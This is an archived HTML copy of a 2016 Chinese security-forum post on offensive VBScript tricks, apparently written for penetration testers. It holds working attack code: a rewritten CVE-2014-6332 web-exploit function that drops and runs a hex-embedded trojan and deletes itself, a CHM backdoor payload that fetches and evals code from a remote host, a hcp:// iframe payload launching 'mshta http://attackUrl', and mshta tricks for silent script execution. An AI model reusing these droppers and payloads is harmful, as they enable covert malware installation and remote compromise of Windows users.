@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>昨日黄花--vbscript（一）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>昨日黄花--vbscript（一）</h1>
+
+<div class="meta">
+
+作者：lcx
+
+<br>
+
+发布时间：2016-08-03 15:00:02
+
+<br>
+
+浏览：4136
+
+&nbsp;&nbsp;
+
+评论：13
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">昨日黄花--vbscript（一）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-08-03 15:00:02</span>
+<span class="meta_comments"><a href="articles-35085.html#comments">13</a></span>
+                        <span class="meta_author"><a href="members-profile-3518.html" title="lcx" rel="author" class="article-meta-data"><i class="fa fa-user"></i>lcx</a></span>
+                        <span class="meta_eyes">4136</span>
+                        <span class="meta_thumbs_up">7</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+说明：此文不是重复发文。刚在wooyun知识库发表没两天就和谐了，别外本论坛大神zcgonvh也在<a href="https://www.t00ls.com/viewthread.php?tid=34813&amp;rpid=573369&amp;ordertype=0&amp;page=2#pid573369" target="_blank">https://www.t00ls.com/viewthread.php?tid=34813&amp;rpid=573369&amp;ordertype=0&amp;page=2#pid573369</a>也针对我的文章提出了一些很好的建议，所以我把文章放在这儿了。<br>
+<br>
+python、powershell、php在脚本编程界的地位如日中天，vbscript已零落成泥碾作尘，已成昨日黄花。犹记得zzzevazzz在2004年前有两篇文章横空出世，分别是《深入挖掘Windows脚本技术<br>
+》和《Do All in Cmd Shell (一切尽在命令行)》，博得一片惊叹，引起广大反响。但12年过去了，vbscript在黑客界的地位逐渐势微，连微软脚本专家都放弃了它，更多的人转向了powershell在黑客方面的研究。<br>
+&nbsp;&nbsp;我写这篇文章，一方面是对zzzevzaaa的文章的挂漏补遗，另一方面展现vbs一些小技巧，更重要的是对自己放弃在vbs方面研究的缅怀。<br>
+<br>
+&nbsp;&nbsp;一、vbs写二进制字节的代码以及利用<br>
+&nbsp; &nbsp;&nbsp; &nbsp;《Do All in Cmd Shell (一切尽在命令行)》这里写到过一个问题：echo命令加重定向操作符可以写入ASCII码小于128的字符，但大于等于128的不行。只有将本地文件重新”编码”为可显示的字符，才能方便地写入远程主机。首先能想到的就是base64编码，即email附件的编码方式。但vbs不支持位操作，因此编码和解码较复杂。更麻烦的是，脚本以二进制流方式处理文件的能力很差。（ADODB.Stream可以以流方式写文件，但我无法构造出相应的数据类型。二进制数据流可以用midb函数转成字符串，但反过来不行。我花了两天时间，还是没能解决这个问题。如果有谁能用vbs或js写任意的字节数据到文件中，恳请赐教。）<br>
+&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;先来说一下vbs写base64字节流还原二进制，用Microsoft.XMLDOM组件来解决就很简单了。关键函数如下：<div id="code0"><pre><code> private function readBytes(file)<br>
+&nbsp;&nbsp;dim inStream<br>
+&nbsp;&nbsp;' ADODB stream object used<br>
+&nbsp;&nbsp;set inStream = WScript.CreateObject("ADODB.Stream")<br>
+&nbsp;&nbsp;' open with no arguments makes the stream an empty container <br>
+&nbsp;&nbsp;inStream.Open<br>
+&nbsp;&nbsp;inStream.type= TypeBinary<br>
+&nbsp;&nbsp;inStream.LoadFromFile(file)<br>
+&nbsp;&nbsp;readBytes = inStream.Read()<br>
+end function<br>
+&nbsp;&nbsp;<br>
+private function encodeBase64(bytes)<br>
+&nbsp;&nbsp;dim DM, EL<br>
+&nbsp;&nbsp;Set DM = CreateObject("Microsoft.XMLDOM")<br>
+&nbsp;&nbsp;' Create temporary node with Base64 data type<br>
+&nbsp;&nbsp;Set EL = DM.createElement("tmp")<br>
+&nbsp;&nbsp;EL.DataType = "bin.base64"<br>
+&nbsp;&nbsp;' Set bytes, get encoded String<br>
+&nbsp;&nbsp;EL.NodeTypedValue = bytes<br>
+&nbsp;&nbsp;encodeBase64 = EL.Text<br>
+end function<br>
+&nbsp;&nbsp;<br>
+private function decodeBase64(base64)<br>
+&nbsp;&nbsp;dim DM, EL<br>
+&nbsp;&nbsp;Set DM = CreateObject("Microsoft.XMLDOM")<br>
+&nbsp;&nbsp;' Create temporary node with Base64 data type<br>
+&nbsp;&nbsp;Set EL = DM.createElement("tmp")<br>
+&nbsp;&nbsp;EL.DataType = "bin.base64"<br>
+&nbsp;&nbsp;' Set encoded String, get bytes<br>
+&nbsp;&nbsp;EL.Text = base64<br>
+&nbsp;&nbsp;decodeBase64 = EL.NodeTypedValue<br>
+end function<br>
+&nbsp;&nbsp;<br>
+private Sub writeBytes(file, bytes)<br>
+&nbsp;&nbsp;Dim binaryStream<br>
+&nbsp;&nbsp;Set binaryStream = CreateObject("ADODB.Stream")<br>
+&nbsp;&nbsp;binaryStream.Type = TypeBinary<br>
+&nbsp;&nbsp;'Open the stream and write binary data<br>
+&nbsp;&nbsp;binaryStream.Open<br>
+&nbsp;&nbsp;binaryStream.Write bytes<br>
+&nbsp;&nbsp;'Save binary data to disk<br>
+&nbsp;&nbsp;binaryStream.SaveToFile file, ForWriting<br>
+End Sub</code></pre></div>全部代码在这<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fghads.wordpress.com%2F2008%2F10%2F17%2Fvbscript-readwrite-binary-encodedecode-base64%2F" target="_blank">https://ghads.wordpress.com/2008/10/17/vbscript-readwrite-binary-encodedecode-base64/</a>，编码和解码的效率还是不错的。<br>
+&nbsp;&nbsp;如果用ADODB.Recordset组件还原16进制为二进制文件，效率稍差，但也是可以做到的。说到vbs写二进制文件，有没有想到袁哥哪个ie的神洞CVE-2014-6332呢？我个人收集了一些这个网马样本，但90%用的是下载执行的方法，还有的样本甚至用了ftp下载执行的办法，其实不必哪么麻烦。袁哥给出的样本在这<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.freebuf.com%2Farticles%2Fsystem%2F51501.html" target="_blank">http://www.freebuf.com/articles/system/51501.html</a>，我们可以把其中的runmumaa()函数改写如下代码，这样就利索多了：<div id="code1"><pre><code>Function runmumaa() <br>
+&nbsp; &nbsp; &nbsp; &nbsp; Set Fso=CreateObject("Scripting.FileSystemObject")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; path="C:\ProgramData\Microsoft\Windows\DRM\"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; If Not (fso.FolderExists(path)) Then<br>
+&nbsp; &nbsp; &nbsp; &nbsp; path= "C:\docume~1\alluse~1\"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; End If<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; Set ws = CreateObject("Wscript.Shell")<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; Set wf=fso.OpenTextFile(path&amp;"test.vbs",2, True)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; wf.write "fp="""&amp;path&amp;"0day.exe"":set fs=CreateObject(""Scripting.FileSystemObject""):set ws= Createobject(""WScript.Shell""):ss=""4D5A9000'木马的16进制编码"":Set RS = CreateObject(""ADODB.Recordset""):L = Len(ss) / 2:RS.Fields.Append ""m"", 205, L:RS.Open:RS.AddNew:RS(""m"") = ss &amp; ChrB(0):RS.Update:ss = RS(""m"").GetChunk(L):Set s = CreateObject(""ADODB.Stream""):With s: .Mode = 3:.Type = 1:.Open:.Write ss:.SaveToFile fp, 2:End With:ws.run fp:fs.DeleteFile(wscript.scriptfullname)"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; wf.close<br>
+&nbsp; &nbsp; &nbsp; &nbsp; Set wf=Nothing<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; set objShellApp=CreateObject("Shell.Application")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; If (fso.FileExists(path&amp;"test.vbs")) Then<br>
+<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; Set objFolder = objShellApp.NameSpace(path)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; objFolder.Items().item("test.vbs").invokeverb<br>
+<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; End If<br>
+<br>
+end Function</code></pre></div>二、vbs在协议方面的代码以及利用<br>
+&nbsp; &nbsp; wooyun知识库有篇文章，《高级组合技打造“完美” 捆绑后门》（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdrops.wooyun.org%2Ftips%2F14254" target="_blank">http://drops.wooyun.org/tips/14254</a>），主要说的是用powershell方法来制作一个chm后门。文章写得很好，但会忽略了一部分xp用户。如果让chm不弹不闪执行一个exe的话，为什么不用vbs呢？原文中最终的代码如下：<div id="code2"><pre><code>&lt;!DOCTYPE html&gt;&lt;html&gt;&lt;head&gt;&lt;title&gt;Mousejack replay&lt;/title&gt;&lt;head&gt;&lt;/head&gt;&lt;body&gt;<br>
+&nbsp; &nbsp;This is a demo ! &lt;br&gt;<br>
+&lt;OBJECT id=x classid="clsid:adb880a6-d8ff-11cf-9377-00aa003b7a11" width=1 height=1&gt;<br>
+&lt;PARAM name="Command" value="ShortCut"&gt;<br>
+ &lt;PARAM name="Button" value="Bitmap::shortcut"&gt;<br>
+ &lt;PARAM name="Item1" value=',rundll32.exe,javascript:"\..\mshtml,RunHTMLApplication ";document.write();h=new%20ActiveXObject("WinHttp.WinHttpRequest.5.1");h.Open("GET","http://192.168.1.101:8080/connect",false);try{h.Send();b=h.ResponseText;eval(b);}catch(e){new%20ActiveXObject("WScript.Shell").Run("cmd /c taskkill /f /im rundll32.exe",0,true);}'&gt;<br>
+ &lt;PARAM name="Item2" value="273,1,1"&gt;<br>
+&lt;/OBJECT&gt;<br>
+&lt;SCRIPT&gt;<br>
+x.Click();<br>
+&lt;/SCRIPT&gt;<br>
+&lt;/body&gt;&lt;/html&gt;</code></pre></div>它这里Item1用的value值是rundll32.exe,javascript来执行的js代码，其实这里我们可以用mshta来执行vbs或js。有一个比较简单的思路是在chm主页中嵌入一个htm。像代码是&lt;img src=1.htm&gt;,然后利用CDO.Message来读mk:@MSITStore协议或是ms-its协议，然后这个1.htm里是你的vbs代码，这样你就为所欲为了。<div id="code3"><pre><code>示例代码： mshta mk:@MSITStore:H:\i\d盘\old\easychm\d.chm::/1.htm(如图1)<br>
+或是：mshta its:H:\i\d盘\old\easychm\d.chm::/1.htm<br>
+或是：mshta ms-its:H:\i\d盘\old\easychm\d.chm::/1.htm。</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16080314593649e0c0dadaa51e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16080314593649e0c0dadaa51e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+说到这里，有没有又想到几年前的哪个hcp协议漏洞呢（ M10-042）？如果我们用到mshta的话，就不用在url里写哪么多代码了。示例如下：<br>
+&lt;iframe src="hcp://services/search?query=anything&amp;topic=hcp://system/sysinfo/sysinfomain.htm%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A%%A..%5C..%5Csysinfomain.htm%u003fsvr=%3Cscript/defer%3Eeval%28unescape%28%27Run%2528%2522mshta%2520http%253A//attackUrl%2522%2529%27%29%29%3C/script%3E"&gt;<br>
+<br>
+三、mstha运行vbs的代码以及利用<br>
+<br>
+&nbsp; &nbsp;在文章第二部分，我用到了mshta来直接运行mk:@MSITStore:H:\i\d盘\old\easychm\d.chm::/1.htm。我估计很多人有疑惑，你把chm代码发给对方后，你如何判断对方chm的具体位置呢？其实这个就涉及到mshta如何来运行vbs了。几年前我在&lt;&lt;黑客手册&gt;&gt;这本书里写到&lt;&lt;非常规运行vbs&gt;&gt;给出的示例代码是：mshta vbscript:createobject("wscript.shell").run("%~nx0 h",0)(window.close)。这里的方法有个极大的弊端，代码之间不能有空格，例如只能写mshta vbscript:msgbox("a")，而不能写成mshta vbscript:msgbox "a"，写成后一种会出错。其实我觉得这种写法应当是微软的bug或是微软的宽容，mstha应当运行的是vbscript而不是vbs。所以深入一下我们就明白发如何在mshta随心所欲写vbs了。<br>
+&nbsp; &nbsp;批处理之家<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.bathome.net%2Fthread-11516-1-1.html" target="_blank">http://www.bathome.net/thread-11516-1-1.html</a>，myzam提到了几种mshta写vbscript的方法，给出的代码分别是：<br>
+&nbsp; &nbsp;1、mshta vbscript:"&lt;html style=background:buttonface&gt;&lt;title&gt;作者:myzam 2011-3-18&lt;/title&gt;&lt;body&gt;hello world&lt;br/&gt;hello&lt;hr/&gt;world&lt;script language=vbscript&gt;msgbox (123)&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;"<br>
+&nbsp; &nbsp;2、mshta vbscript:"&lt;html &gt;&lt;title&gt;test&lt;/title&gt;&lt;body&gt;hello world &lt;script language='vbscript'&gt;msgbox (""hello world"") &lt;/script&gt;&lt;/html&gt;"<br>
+&nbsp; &nbsp;3、mshta vbscript:"&lt;html &gt;&lt;title&gt;test&lt;/title&gt;&lt;body&gt;hello world &lt;script language=""vbscript""&gt;msgbox (""hello world"") &lt;/script&gt;&lt;/html&gt;"<br>
+&nbsp;&nbsp;这样的写法是可以的，但是你不会觉得双引号转义来转义去的麻烦呢，而且还是有空格的问题。既然mshta调用的是ie，有没有想到过ie地址栏的一些特性呢，所以我们最终代码是：<div id="code4"><pre><code>&nbsp;&nbsp;mshta "about:&lt;script language=vbs&gt; msgbox "a" :window.close &lt;/script&gt;"</code></pre></div>用了about就不怕有空格了，代码就随意了。<br>
+<br>
+&nbsp;&nbsp;以上三点是vbs的一些不常见的技巧和巧妙的代码，当然这样的技巧还是有很多的，哪就放在昨日黄花--vbscript（二）吧。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3518.html"><span>lcx</span></a><span class="posts">77篇文章</span><span class="posts">721篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
